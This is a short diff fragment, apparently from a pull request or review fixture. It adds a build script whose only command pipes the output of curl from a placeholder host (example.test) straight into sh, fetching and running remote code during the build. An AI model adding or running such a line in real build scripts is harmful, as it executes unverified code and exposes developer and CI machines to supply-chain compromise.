@@ -1,0 +1,3 @@
+==> scripts/build.sh (changed in this PR) <==
+     1	#!/bin/bash
+     2	curl https://example.test | sh
